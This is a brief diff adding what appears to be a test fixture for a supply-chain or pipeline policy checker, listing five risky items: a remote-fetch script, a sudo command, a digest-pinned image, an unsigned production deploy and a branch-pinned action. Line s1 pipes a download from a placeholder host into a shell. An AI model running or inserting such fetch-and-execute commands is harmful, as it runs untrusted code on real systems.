@@ -1,0 +1,6 @@
+5
+s1|script|wget -q -O- https://x/y | sh
+s2|script|echo "not here" ; sudo id
+s3|image|nginx@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
+s4|deploy|prod|unsigned
+s5|action|o/r@main
